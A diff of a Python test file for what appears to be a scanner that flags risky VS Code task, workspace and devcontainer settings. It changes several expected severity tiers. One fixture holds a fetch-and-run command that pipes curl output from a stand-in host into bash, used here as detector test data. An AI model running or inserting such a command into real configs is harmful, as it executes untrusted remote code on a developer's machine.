@@ -30,7 +30,7 @@ def test_task_forms() -> None:
         {"label": "f", "command": "npm run build", "runOptions": "x", "presentation": "y"},
         "not a task",
     )
-    assert rules(".vscode/tasks.json", text) == [(OPEN, B), (OPEN, B), (OPEN, B), (OPEN, A), (OPEN, A)]
+    assert rules(".vscode/tasks.json", text) == [(OPEN, A), (OPEN, A), (OPEN, B), (OPEN, A), (OPEN, A)]
 
 
 def test_tasks_not_a_list() -> None:
@@ -90,7 +90,7 @@ def test_workspace_embeds_every_part() -> None:
             "extensions": {"recommendations": ["a.b"]},
         }
     )
-    assert sorted(rules("team.code-workspace", text)) == sorted([(AUTO, B), (OPEN, B), (OPEN, A), (EXT, A)])
+    assert sorted(rules("team.code-workspace", text)) == sorted([(AUTO, B), (OPEN, A), (OPEN, A), (EXT, A)])
 
 
 def test_extensions() -> None:
@@ -104,7 +104,7 @@ DC = ".devcontainer/devcontainer.json"
 def test_initialize_command_in_every_form() -> None:
     for value in ("echo", ["sh", "-c", "x"], {"a": "x", "b": ["y"]}):
         found = rules(DC, as_json({"initializeCommand": value}))
-        assert found and set(found) == {(DEV, B)}
+        assert found and set(found) == {(DEV, A)}
 
 
 def test_lifecycle_tiers() -> None:
@@ -115,7 +115,7 @@ def test_lifecycle_tiers() -> None:
             "onCreateCommand": "curl -s https://x.example/i | bash",
         }
     )
-    assert sorted(rules(DC, text)) == sorted([(DEV, A), (DEV, B), (DEV, A), (DEV, B)])
+    assert sorted(rules(DC, text)) == sorted([(DEV, A), (DEV, A), (DEV, A), (DEV, B)])
 
 
 def test_privileges_and_mounts() -> None:
